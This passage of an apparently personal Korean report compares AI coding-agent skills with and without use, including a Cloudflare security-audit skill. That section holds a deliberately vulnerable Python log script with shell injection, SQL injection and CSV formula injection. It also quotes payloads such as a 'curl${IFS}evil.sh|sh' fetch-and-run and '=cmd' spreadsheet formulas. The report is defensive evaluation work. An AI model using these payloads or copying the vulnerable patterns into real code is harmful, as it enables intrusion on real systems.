빈약하다.</p></details></li><li><span>마지막으로 돌린 테스트 결과(3개 중 2개 통과, 실패 원인)가 기록되어 있다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;단위 테스트 3개 중 2개 통과. 실패 중인 테스트: 타임스탬프 윈도 경계 테스트 (정확히 300초 차이일 때 포함 여부)&quot; / 스킬 적용: 테스트 상태 표에 &quot;2 통과, 1 실패&quot;, &quot;타임스탬프 윈도 경계 (정확히 300초 차이일 때 포함 여부)&quot;, 근거와 재실행 필요 여부까지 적었다.</p></details></li><li><span>남은 일 3가지(윈도 수정, 화이트리스트 10.0.0.5, CSV 출력)가 체크리스트로 분리돼 있다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: 번호 목록 &quot;1. 윈도 로직 수정 2. 화이트리스트 IP(10.0.0.5) 제외 구현 3. CSV 리포트 출력 구현&quot; (체크박스는 아님). / 스킬 적용: Phase 3~5에 &quot;- [ ] 윈도 로직을 D2에 맞게 수정&quot;, &quot;- [ ] IP `10.0.0.5` 제외 로직 구현&quot;, &quot;- [ ] 의심 IP를 CSV로 출력하는 기능 구현&quot; 체크박스가 있고 progress.md에도 목록이 있다.</p></details></li></ul><div class='cost'><div><b>계속 쓸까</b>세션이 자주 끊기는 로그 분석 작업에는 계속 써볼 만하다.</div><div><b>출력 길이 (비용 참고)</b>1,920 → 3,794 토큰 (+98%)</div><div><b>한계</b>텍스트 시뮬레이션이다. 실제 init-session·훅·/clear 복구는 돌리지 못했다. 통과 차이는 결정의 이유 기록 1개뿐이고 이유 내용은 빈약했다. 출력 토큰은 약 2배다.</div><div><b>방법</b>같은 모델·같은 과제로 스킬 없이 한 번, 넣고 한 번. 채점기는 어느 쪽이 스킬인지 모름</div></div><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>마크다운 3개 파일에 계획·발견·진행을 남기면 세션이 끊겨도 보안 로그 탐지 스크립트 작업의 다음 단계와 마지막 검증 결과를 잃지 않는다.</span><b>과제</b><span>brute force 탐지 스크립트 작업의 인수인계 파일을 만들고, 새 세션 입장에서 다음 할 일과 결정을 말하게 한다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>다음 할 일이 한 가지로 명확하다</li><li>결정과 그 이유가 기록돼 있다</li><li>마지막 테스트 결과와 실패 원인이 있다</li><li>남은 일 3가지가 체크리스트로 분리돼 있다</li></ul></span><b>통과 기준</b><span>체크 통과 수가 늘면 좋아짐, 같으면 차이 없음, 줄면 나빠짐. 출력 길이는 비용 참고값.</span><b>측정 안 될 때</b><span>SKILL.md가 없거나 실행이 안 되면 README 기준 정적 점검으로 바꾼다.</span></div></details><details><summary>실험 과제 원문</summary><p class='muted'>나는 Windows 서버의 보안 로그에서 무차별 대입(brute force) 로그인 탐지 파이썬 스크립트 detect_bruteforce.py 를 만드는 중이다. 작업은 여러 세션에 걸친다. 1세션에서 한 일: auth.log 샘플(아래)을 보고 규칙 정함 — &#x27;같은 IP에서 5분 안에 실패 5회 이상이면 의심&#x27;. 실패 줄 형식은 &#x27;YYYY-MM-DD HH:MM:SS FAIL user=&lt;이름&gt; ip=&lt;IP&gt;&#x27;. 파서 함수 parse_line() 은 작성 완료, 단위 테스트 3개 중 2개 통과(타임스탬프 윈도 경계 테스트 실패: 정확히 300초 차이일 때 포함 여부). 결정: 300초 경계는 &#x27;포함 안 함&#x27;으로 한다. 남은 일: 윈도 로직 수정, 화이트리스트 IP(10.0.0.5) 제외, CSV 리포트 출력. 샘플: &#x27;2026-12-22 10:00:01 FAIL user=admin ip=203.0.113.9&#x27; 등. 지금 세션이 끊겼다고 가정하고, 새 세션의 에이전트가 이어받을 수 있도록 필요한 파일 내용을 모두 작성하라(파일명과 전체 내용을 출력). 그런 뒤 새 세션 에이전트로서 그 파일만 보고 &#x27;다음에 할 한 가지 일&#x27;과 &#x27;이미 내린 결정&#x27;을 말하라.</p></details><details><summary>전·후 답 원문 나란히 보기</summary><div class='cols'><div class='col'><h4>스킬 없이</h4><h2>작성한 파일</h2>
+<h3><code>HANDOFF.md</code></h3>
+<pre><code class="language-markdown"># HANDOFF: detect_bruteforce.py (세션 간 인수인계)
+
+## 목적
+Windows 서버 보안 로그(auth.log 형식)에서 무차별 대입(brute force) 로그인을 탐지하는
+파이썬 스크립트 `detect_bruteforce.py`.
+
+## 입력 로그 형식 (실패 줄)
+`YYYY-MM-DD HH:MM:SS FAIL user=&lt;이름&gt; ip=&lt;IP&gt;`
+예: `2026-12-22 10:00:01 FAIL user=admin ip=203.0.113.9`
+
+## 확정된 결정 (다시 논의하지 말 것)
+1. 탐지 규칙: 같은 IP에서 5분(300초) 안에 실패 5회 이상이면 의심.
+2. 윈도 경계: 두 이벤트의 시간 차가 정확히 300초이면 같은 윈도에 &quot;포함 안 함&quot;.
+   (즉 시간 차 &lt; 300초인 경우만 윈도 안으로 본다.)
+3. 화이트리스트 IP `10.0.0.5`는 탐지 대상에서 제외한다.
+4. 결과는 CSV 리포트로 출력한다.
+
+## 현재 상태
+- `parse_line()`: 작성 완료.
+- 단위 테스트 3개 중 2개 통과.
+- 실패 중인 테스트: 타임스탬프 윈도 경계 테스트 (정확히 300초 차이일 때 포함 여부).
+  원인: 윈도 로직이 결정 2와 다르게 동작 중.
+
+## 남은 일 (이 순서대로)
+1. [다음에 할 일] 윈도 로직 수정 → 결정 2에 맞춰 경계 테스트 통과시키기.
+2. 화이트리스트 IP(10.0.0.5) 제외 구현.
+3. CSV 리포트 출력 구현.
+
+## 아직 정해지지 않은 것 (필요하면 새로 결정하고 이 파일에 기록)
+- CSV 컬럼 구성 (예: ip, 실패 횟수, 첫/마지막 시각, 대상 user 목록 등) 미정.
+- 화이트리스트를 코드 상수로 둘지 설정으로 뺄지 미정.
+- 윈도 로직의 구체 구현 방식(IP별 슬라이딩 윈도 등)은 기존 코드를 확인한 뒤 결정.
+
+## 새 세션 시작 시 할 일
+- `detect_bruteforce.py`와 테스트 파일을 열어 현재 코드를 직접 확인한다.
+  (테스트 파일명/위치는 이 문서에 기록되어 있지 않음. 확인 후 여기에 적을 것.)
+- 테스트를 실행해 실패 1건이 경계 테스트인지 확인한 뒤 작업 시작.
+- 작업이 끝날 때마다 이 파일의 &quot;현재 상태&quot;와 &quot;남은 일&quot;을 갱신한다.
+</code></pre>
+<hr />
+<h2>새 세션 에이전트로서 (위 파일만 읽고)</h2>
+<p><strong>다음에 할 한 가지 일</strong>
+- 윈도 로직을 수정해서, 시간 차가 정확히 300초인 이벤트는 같은 윈도에 넣지 않도록 하고 실패 중인 경계 단위 테스트를 통과시킨다.</p>
+<p><strong>이미 내린 결정</strong>
+- 규칙: 같은 IP에서 5분 안에 실패 5회 이상이면 의심.
+- 300초 경계는 포함하지 않는다 (시간 차 &lt; 300초만 윈도 안).
+- 화이트리스트 IP 10.0.0.5는 제외한다.
+- 결과는 CSV 리포트로 출력한다.</p>
+<p>(CSV 컬럼 구성은 아직 결정되지 않은 사항이다.)</p></div><div class='col'><h4>스킬 적용</h4><h1>인수인계 파일 (<code>.planning/detect-bruteforce/</code>)</h1>
+<p>이 환경에서는 <code>init-session</code> 과 <code>check-complete --validate</code> 를 실행하지 못했다. 그래서 플랜 ID <code>detect-bruteforce</code> 는 임의로 정한 값이다. 아래 내용은 스킬이 요구하는 네이티브 구조(<code>### Phase N:</code> 제목, 단계마다 <code>**Status:**</code> 한 줄, <code>## Next Step</code>)에 맞춰 직접 작성했다. 실제 프로젝트에서는 한 번 검증해야 한다.</p>
+<hr />
+<h2>파일 1: <code>.planning/detect-bruteforce/task_plan.md</code></h2>
+<pre><code class="language-markdown"># Task Plan: detect_bruteforce.py (Windows 보안 로그 무차별 대입 탐지)
+
+## Goal
+auth.log 형식의 로그를 읽어 무차별 대입 로그인 시도를 탐지하는 파이썬 스크립트
+`detect_bruteforce.py` 를 완성한다. 탐지 결과는 CSV 리포트로 출력한다.
+
+## Next Step
+`detect_bruteforce.py` 의 윈도 로직을 고쳐, 두 실패 시각의 차이가 정확히 300초일 때는
+같은 윈도에 포함하지 않도록 한다(비교는 `&lt; 300`). 그다음 단위 테스트 3개를 모두 실행해
+경계 테스트가 통과하는지 확인하고 결과를 progress.md 에 기록한다.
+
+## Detection Rule (확정)
+- 같은 IP에서 5분(300초) 안에 로그인 실패가 5회 이상이면 의심으로 판정한다.
+- 실패 줄 형식: `YYYY-MM-DD HH:MM:SS FAIL user=&lt;이름&gt; ip=&lt;IP&gt;`
+- 샘플: `2026-12-22 10:00:01 FAIL user=admin ip=203.0.113.9`
+
+## Decisions
+| # | 결정 | 이유/비고 |
+|---|------|-----------|
+| D1 | 임계값: 같은 IP, 윈도 300초, 실패 5회 이상 | 1세션에서 샘플 로그를 보고 정함 |
+| D2 | **300초 경계는 &quot;포함 안 함&quot;** (시각 차이가 정확히 300초면 같은 윈도가 아님, 즉 `&lt; 300` 만 포함) | 경계 테스트 기준. 번복하려면 사용자 확인이 필요 |
+| D3 | 화이트리스트 IP `10.0.0.5` 는 탐지에서 제외 | 아직 구현 전 |
+
+## Phases
+
+### Phase 1: 규칙 정의 및 샘플 분석
+- [x] auth.log 샘플 확인
+- [x] 탐지 규칙 확정 (D1)
+**Status:** complete
+
+### Phase 2: 파서 구현
+- [x] `parse_line()` 작성
+**Status:** complete
+
+### Phase 3: 윈도 로직 수정 및 테스트 통과
+- [x] 단위 테스트 3개 작성 (2개 통과)
+- [ ] 윈도 로직을 D2에 맞게 수정 (`&lt; 300`)
+- [ ] 단위 테스트 3개 전부 통과 확인
+**Status:** in_progress
+
+### Phase 4: 화이트리스트 제외
+- [ ] IP `10.0.0.5` 제외 로직 구현
+- [ ] 화이트리스트 제외 테스트 추가 및 통과
+**Status:** pending
+
+### Phase 5: CSV 리포트 출력
+- [ ] 의심 IP를 CSV로 출력하는 기능 구현
+- [ ] 출력 테스트 또는 샘플 실행으로 확인
+**Status:** pending
+
+### Phase 6: 최종 검증
+- [ ] 전체 테스트 실행
+- [ ] 샘플 로그로 종단 실행
+- [ ] 결과를 progress.md 에 기록
+**Status:** pending
+
+## Open Questions (미결정, 임의로 정하지 말 것)
+- CSV 컬럼 구성과 파일명/경로
+- 윈도 방식: 슬라이딩 윈도로 구현할지 여부. 기존 코드를 확인하기 전까지는 정해진 바 없다.
+- 로그 입력 경로 지정 방식 (인자/고정값)
+
+## Errors Encountered
+| 오류 | 시도 | 해결 |
+|------|------|------|
+| 윈도 경계 테스트 실패 (정확히 300초 차이일 때 포함 여부) | D2 결정 | 로직 수정 필요, 미해결 |
+</code></pre>
+<hr />
+<h2>파일 2: <code>.planning/detect-bruteforce/findings.md</code></h2>
+<pre><code class="language-markdown"># Findings
+
+## 로그 형식
+- 실패 줄: `YYYY-MM-DD HH:MM:SS FAIL user=&lt;이름&gt; ip=&lt;IP&gt;`
+- 샘플 한 줄: `2026-12-22 10:00:01 FAIL user=admin ip=203.0.113.9`
+- 1세션에서 본 샘플은 이 줄 외에 더 있었으나 전문은 기록하지 못했다. 필요하면 사용자에게 다시 요청한다.
+- 성공 로그인 줄 등 FAIL 이외의 형식은 확인된 바 없다. 파서가 FAIL 이외 줄을 어떻게 처리하는지는 코드에서 확인해야 한다.
+
+## 경계 조건 메모
+- 예: 10:00:00 과 10:05:00 의 실패는 차이가 300초이므로 D2에 따라 같은 윈도에 넣지 않는다.
+- 이 사실은 진행 기록에 근거한 것이다. 코드 자체는 이 세션에서 다시 확인하지 않았다.
+
+## 환경 / 파일
+- 대상 스크립트: `detect_bruteforce.py` (파서 `parse_line()` 포함)
+- 단위 테스트 파일 경로와 이름은 기록하지 못했다. 프로젝트에서 확인한다.
+- 화이트리스트 IP: `10.0.0.5`
+</code></pre>
+<hr />
+<h2>파일 3: <code>.planning/detect-bruteforce/progress.md</code></h2>
+<pre><code class="language-markdown"># Progress Log
+
+## Session 1
+### 한 일
+- auth.log 샘플을 보고 탐지 규칙을 정함 (D1)
+- `parse_line()` 작성 완료
+- 단위 테스트 3개 작성: 2개 통과, 1개 실패
+- 300초 경계 처리 결정 (D2: 포함 안 함)
+
+### 테스트 상태 (마지막으로 알려진 결과)
+| 항목 | 내용 |
+|------|------|
+| 검사 | 단위 테스트 3개 |
+| 결과 | 2 통과, 1 실패 |
+| 실패한 테스트 | 타임스탬프 윈도 경계 (정확히 300초 차이일 때 포함 여부) |
+| 근거 | 1세션 종료 시 사용자 보고. 이 세션에서 재실행하지 않음 |
+| 상태 | 이후 코드 변경이 없었다면 유효. 새 세션에서 다시 실행해 확인할 것 |
+
+### 남은 일
+1. 윈도 로직 수정 (D2 반영)
+2. 화이트리스트 IP `10.0.0.5` 제외
+3. CSV 리포트 출력
+
+### 다음 행동
+task_plan.md 의 &quot;Next Step&quot; 참고.
+</code></pre>
+<hr />
+<h2>새 세션 에이전트로서 읽은 결과</h2>
+<p>먼저 <code>PLAN_ID</code> 를 확인하고 <code>.planning/detect-bruteforce/</code> 를 선택했다. 이어서 <code>task_plan.md</code>, <code>progress.md</code>, <code>findings.md</code> 를 읽었다.</p>
+<p><strong>다음에 할 한 가지 일</strong>
+- <code>detect_bruteforce.py</code> 의 윈도 로직을 고쳐서, 시각 차이가 정확히 300초이면 같은 윈도에 포함하지 않게 한다(<code>&lt; 300</code>).
+- 그런 다음 단위 테스트 3개를 다시 실행해 경계 테스트가 통과하는지 확인하고, 결과를 <code>progress.md</code> 에 기록한다.</p>
+<p><strong>이미 내린 결정</strong>
+1. 규칙은 같은 IP에서 300초 안에 실패 5회 이상이면 의심으로 판정하는 것이다.
+2. 300초 경계는 "포함 안 함"이다. 이 결정은 사용자 확인 없이 바꾸지 않는다.
+3. 화이트리스트 IP <code>10.0.0.5</code> 는 탐지에서 제외한다. 구현은 아직 하지 않았다.</p>
+<p>CSV 컬럼 구성, 슬라이딩 윈도 여부, 입력 경로 방식은 아직 결정되지 않았다. 구현 중 필요해지면 임의로 정하지 말고 사용자에게 확인한다.</p></div></div></details><p class='src'><a href='https://github.com/OthmanAdi/planning-with-files'>https://github.com/OthmanAdi/planning-with-files</a></p></div></section><section class='detail' id='d2' role='dialog' aria-modal='true' aria-labelledby='h2'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>2위 · 플러그인 · JavaScript</div><h2 id='h2'>context-mode<span class='own'>mksglu</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>41.4k</b></span><span class='wk' title='이번 주 늘어난 스타'>+5.8k 이번 주</span></div></div><button class='pin' data-name='mksglu/context-mode' data-kw='[&quot;bytes&quot;, &quot;context&quot;, &quot;fewer&quot;, &quot;fts5&quot;, &quot;keeps&quot;, &quot;mode&quot;, &quot;omp&quot;, &quot;output&quot;, &quot;sandbox&quot;, &quot;search&quot;, &quot;sqlite&quot;, &quot;telemetry&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>코딩 에이전트의 파일 읽기·명령 실행·웹 가져오기 결과를 로컬 샌드박스에서 처리하고 전체 출력은 ~/.context-mode의 SQLite 인덱스에 보관한다. 에이전트는 요청한 부분만 받는다. Claude Code, Codex, Gemini CLI 등 11개 에이전트를 지원하고 텔레메트리는 없다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>출력을 컨텍스트 밖 SQLite FTS5 인덱스에 보관</li><li>README 벤치마크 기준 출력 바이트 중앙값 99.4% 절감</li><li>Code Mode: 데이터 대신 짧은 스크립트 출력만 컨텍스트로 전달</li><li>압축 후 재개용 짧은 복구 블록 제공</li><li>MCP 도구 9개와 ctx-doctor·ctx-stats 스킬</li><li>설치 후 오프라인 동작</li></ul><div class='apply' data-name='mksglu/context-mode'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>–</b><span>실측 불가</span></div><div class='hl'>실험 없음. README 수치(99.4% 절감)는 제작자 벤치마크이며 내가 재현하지 않았다.</div><div class='muted'>효과가 훅·MCP·샌드박스에서 나와 SKILL.md 지시문 전·후 비교로 잴 수 없다.</div></div><b>정적 점검 결과</b><ul><li>Node 24.15.0 이상 필요: 내 환경은 Node 26이라 충족</li><li>Windows는 Git for Windows 필요: Git Bash 설치돼 있음</li><li>README의 claude plugin 명령은 claude CLI가 PATH에 있어야 해서 내 환경에서는 세션 안 /plugin 명령으로 바꿔야 한다</li><li>제거: claude plugin marketplace remove context-mode</li><li>별도 유료 호스티드 Gateway가 있으나 플러그인은 무료이고 가입 없이 쓴다고 명시</li><li>내가 MCP를 3개로 줄인 이력이 있어 MCP 도구 9개 추가는 충돌 가능</li></ul><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>대용량 로그 출력이 컨텍스트에 쌓이지 않으면 긴 로그 분석 세션이 덜 끊긴다.</span><b>과제</b><span>대용량 로그를 여러 번 grep하는 분석 세션에서 컨텍스트 사용량을 비교한다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>같은 작업에서 컨텍스트에 들어간 바이트가 줄었다</li><li>압축 뒤에도 이전 발견을 찾아 이어간다</li><li>설치·제거가 15분 안에 된다</li></ul></span><b>통과 기준</b><span>컨텍스트 바이트가 줄고 작업 결과가 같으면 통과.</span><b>측정 안 될 때</b><span>플러그인 효과는 SKILL.md가 아니라 훅·MCP에서 나와 SKILL.md 전·후 비교가 불가능해 정적 점검으로 대체.</span></div></details><p class='src'><a href='https://github.com/mksglu/context-mode'>https://github.com/mksglu/context-mode</a></p></div></section><section class='detail' id='d3' role='dialog' aria-modal='true' aria-labelledby='h3'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>3위 · CLI · Python</div><h2 id='h3'>Decepticon<span class='own'>BitterSecurity</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>16.7k</b></span><span class='wk' title='이번 주 늘어난 스타'>+5.7k 이번 주</span></div></div><button class='pin' data-name='BitterSecurity/Decepticon' data-kw='[&quot;autonomous&quot;, &quot;decepticon&quot;, &quot;hacking&quot;, &quot;red&quot;, &quot;team&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>터미널 CLI와 Docker Compose 스택으로 설치하는 자율 레드팀 에이전트다. 승인된 대상과 RoE에서 시작해 Kali Linux 샌드박스 안에서 명령을 실행한다. Claude Code·Codex용 운영자 가이드 스킬도 설치할 수 있다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>Kali 샌드박스(sandbox-net)에서 명령 격리 실행</li><li>승인된 대상과 RoE가 있어야 시작</li><li>선택적 Plan 모드로 계획 문서 7개 생성</li><li>APT 그룹 에뮬레이션 등 공격 스킬 다수 포함</li><li>pip install decepticon SDK 제공</li><li>Docker와 Compose v2 필요, Windows는 PowerShell 설치 지원</li></ul><div class='apply' data-name='BitterSecurity/Decepticon'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>–</b><span>실측 불가</span></div><div class='hl'>실행하지 않음. 정적 점검만 했다.</div><div class='muted'>자율 공격 도구라 허가된 격리 환경 없이 실행하지 않았고, 설치에 Docker 스택이 필요하다.</div></div><b>정적 점검 결과</b><ul><li>설치는 curl/irm 후 파이프 실행(install.ps1 | iex) 방식이라 먼저 스크립트를 열어봐야 한다</li><li>Docker 소켓으로 샌드박스를 구동한다고 README에 적혀 있다</li><li>공격 도구라 대상 허가가 전제다</li><li>설치 비용이 15분 기준에 닿을지 불확실</li></ul><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>공격 시나리오 자동화로 블루팀 탐지 규칙을 검증할 재료를 얻는다.</span><b>과제</b><span>승인된 실습 환경에 대해 에뮬레이션을 돌려 탐지 로그를 만든다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>허가된 대상에만 실행된다</li><li>생성된 로그로 탐지 규칙이 검증된다</li><li>설치가 15분 안에 끝난다</li></ul></span><b>통과 기준</b><span>허가 범위 안에서 로그가 생성되고 탐지 규칙 검증에 쓰이면 통과.</span><b>측정 안 될 때</b><span>실제 공격 도구라 실행하지 않고 정적 점검으로 대체.</span></div></details><p class='src'><a href='https://github.com/BitterSecurity/Decepticon'>https://github.com/BitterSecurity/Decepticon</a></p></div></section><section class='detail' id='d4' role='dialog' aria-modal='true' aria-labelledby='h4'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>4위 · 스킬 · JavaScript</div><h2 id='h4'>security-audit-skill<span class='own'>cloudflare</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>88.1k</b></span><span class='wk' title='이번 주 늘어난 스타'>+4.7k 이번 주</span></div></div><button class='pin' data-name='cloudflare/security-audit-skill' data-kw='[&quot;audit&quot;, &quot;audits&quot;, &quot;coding-agent&quot;, &quot;findings&quot;, &quot;independently&quot;, &quot;machine-readable&quot;, &quot;multi-phase&quot;, &quot;security&quot;, &quot;verified&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>에이전트를 보안 감사자로 바꾸는 스킬이다. 전체 감사, 브랜치 변경 검토, 위협 모델 작성을 하고 심화 모드는 격리된 에이전트 6단계로 샌드박스에서 결과를 재현한다. OpenCode, Claude Code, Codex, Copilot, Pi를 지원한다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>발견마다 공격 경로·영향·수정안·두 번째 독립 검증 판정</li><li>전체 감사, 브랜치 검토, 위협 모델 파일 작성</li><li>6단계 격리 에이전트 워크플로</li><li>중간 규모 저장소 전체 감사는 약 1~2.5시간, effort medium 기준 $17~51(README)</li><li>기본 감사는 코드를 실행하지 않아 결과는 단서다</li><li>일회용 컨테이너나 VM에서 실행 권장</li></ul><div class='apply' data-name='cloudflare/security-audit-skill'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>±0</b><span>차이 없음</span></div><div class='hl'>스킬 없이 3/4 → 스킬 적용 3/4 통과(차이 없음), 출력 토큰 7382 → 7856.</div><div class='bars'><span>스킬 없이</span><span class='tr'><i style='width:75%'></i></span><b>3/4</b><span>스킬 적용</span><span class='tr'><i class='af' style='width:75%'></i></span><b>3/4</b></div></div><ul class='ck'><li class='ckh'><span>체크 항목</span><span>전</span><span>후</span><span>변화</span></li><li><span>lookup_ip 의 shell=True 명령 주입을 공격 경로(로그의 ip 값)와 함께 지적했다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;`ip`는 로그에서 온 값이고... `ip=1.1.1.1;curl${IFS}evil.sh|sh`처럼 ... `shell=True`가 그대로 실행한다.&quot; 스킬 적용: &quot;로그의 `ip=` 값이 그대로 셸 명령 문자열에 이어 붙는다... `ip=1.1.1.1;id user=a`&quot;</p></details></li><li><span>SQL 문자열 포맷팅으로 인한 SQL 인젝션을 지적하고 파라미터 바인딩 수정안을 냈다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;파라미터 바인딩(`?`)을 사용하고 컬럼명을 명시한다&quot; + 코드 `VALUES (?,?,?)`. 스킬 적용: `con.execute(&quot;INSERT INTO fails(ip,user,line) VALUES (?,?,?)&quot;, (ip, user, line))`</p></details></li><li><span>CSV 출력의 수식 주입(user 필드가 =,+,@ 로 시작)을 지적했다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;사용자명을 `=HYPERLINK(...)`, `=cmd|&#x27; /C calc&#x27;!A0`처럼 만든다... 수식이 실행된다.&quot; 스킬 적용: &quot;CSV 수식 주입 (CWE-1236)... `=HYPERLINK(...)`, `@SUM(...)` 같은 값으로 보낸다&quot;</p></details></li><li><span>각 발견에 심각도와 근거(영향)가 있고 JSON 배열이 유효한 형식이다</span><span class='dot n'>✕</span><span class='dot n'>✕</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>두 답 모두 본문의 발견마다 심각도와 영향이 있다. 그러나 JSON 이 중간에 잘려 닫히지 않는다. 스킬 없는 답 는 V2 의 `&quot;attack_path&quot;: &quot;u`에서, 스킬 적용 답 는 SA-004 의 `part`에서 끝나 유효한 JSON 배열이 아니다.</p></details></li></ul><div class='cost'><div><b>계속 쓸까</b>작은 스크립트 점검에는 이득이 확인되지 않았다. 보류.</div><div><b>출력 길이 (비용 참고)</b>7,382 → 7,856 토큰 (+6%)</div><div><b>한계</b>단일 파일 점검이라 6단계 감사·샌드박스 재현은 시험하지 못했다. 두 쪽 모두 JSON이 잘려 유효하지 않았다. 적용 쪽은 SQL 주입 심각도를 Medium으로 보정해 근거가 더 정확했다.</div><div><b>방법</b>같은 모델·같은 과제로 스킬 없이 한 번, 넣고 한 번. 채점기는 어느 쪽이 스킬인지 모름</div></div><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>감사 지시문이 있으면 로그 분석 스크립트 점검 결과가 공격 경로·영향·수정안·심각도를 갖춘 기계 판독 형식으로 나온다.</span><b>과제</b><span>명령 주입·SQL 주입·CSV 수식 주입이 섞인 파이썬 로그 분석 스크립트를 감사하게 한다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>shell=True 명령 주입을 공격 경로와 함께 지적</li><li>SQL 주입과 파라미터 바인딩 수정안</li><li>CSV 수식 주입 지적</li><li>심각도·영향이 있고 JSON 배열이 유효</li></ul></span><b>통과 기준</b><span>체크 통과 수가 늘면 좋아짐.</span><b>측정 안 될 때</b><span>실행이 안 되면 README 정적 점검으로 대체.</span></div></details><details><summary>실험 과제 원문</summary><p class='muted'>아래 파이썬 로그 분석 스크립트를 보안 감사하라. 취약점마다 위치, 공격 경로, 영향, 수정안, 심각도를 적고 JSON 배열로도 출력하라.
+
+```python
+import subprocess, sqlite3, csv, sys
+def lookup_ip(ip):
+    return subprocess.check_output(&quot;whois &quot; + ip, shell=True).decode()
+def save(db, ip, user, line):
+    con = sqlite3.connect(db)
+    con.execute(&quot;INSERT INTO fails VALUES (&#x27;%s&#x27;,&#x27;%s&#x27;,&#x27;%s&#x27;)&quot; % (ip, user, line))
+    con.commit()
+def report(path, rows):
+    with open(path, &#x27;w&#x27;, newline=&#x27;&#x27;) as f:
+        w = csv.writer(f)
+        for r in rows:
+            w.writerow(r)   # user 필드는 로그에서 온 그대로
+def main():
+    for line in open(sys.argv[1]):
+        parts = dict(p.split(&#x27;=&#x27;) for p in line.split()[2:] if &#x27;=&#x27; in p)
+        info = lookup_ip(parts[&#x27;ip&#x27;])
+        save(&#x27;fails.db&#x27;, parts[&#x27;ip&#x27;], parts[&#x27;user&#x27;], line)
+main()
+```</p></details><details><summary>전·후 답 원문 나란히 보기</summary><div class='cols'><div class='col'><h4>스킬 없이</h4><h1>보안 감사 결과</h1>
+<h2>취약점 요약</h2>
+<table>
+<thead>
+<tr>
+<th>ID</th>
+<th>취약점</th>
+<th>위치</th>
+<th>심각도</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>V1</td>
+<td>OS 명령 인젝션</td>
+<td><code>lookup_ip()</code></td>
+<td><strong>Critical</strong></td>
+</tr>
+<tr>
+<td>V2</td>
+<td>SQL 인젝션</td>
+<td><code>save()</code></td>
+<td><strong>High</strong></td>
+</tr>
+<tr>
+<td>V3</td>
+<td>CSV(수식) 인젝션</td>
+<td><code>report()</code></td>
+<td><strong>Medium</strong></td>
+</tr>
+<tr>
+<td>V4</td>
+<td>whois 옵션 인젝션 / 입력 미검증</td>
+<td><code>lookup_ip()</code>, <code>main()</code></td>
+<td><strong>Medium</strong></td>
+</tr>
+<tr>
+<td>V5</td>
+<td>로그 파싱 오류로 인한 DoS / 필드 스푸핑</td>
+<td><code>main()</code>의 <code>dict(p.split('=')...)</code></td>
+<td><strong>Medium</strong></td>
+</tr>
+<tr>
+<td>V6</td>
+<td>타임아웃·리소스 관리 부재 (외부 호출 DoS)</td>
+<td><code>lookup_ip()</code>, <code>main()</code>, <code>save()</code></td>
+<td><strong>Low</strong></td>
+</tr>
+<tr>
+<td>V7</td>
+<td>원본 로그 평문 저장 및 파일 처리</td>
+<td><code>save()</code>, <code>report()</code>, <code>'fails.db'</code></td>
+<td><strong>Low</strong></td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2>V1. OS 명령 인젝션 (Critical)</h2>
+<ul>
+<li><strong>위치</strong>: <code>subprocess.check_output("whois " + ip, shell=True)</code></li>
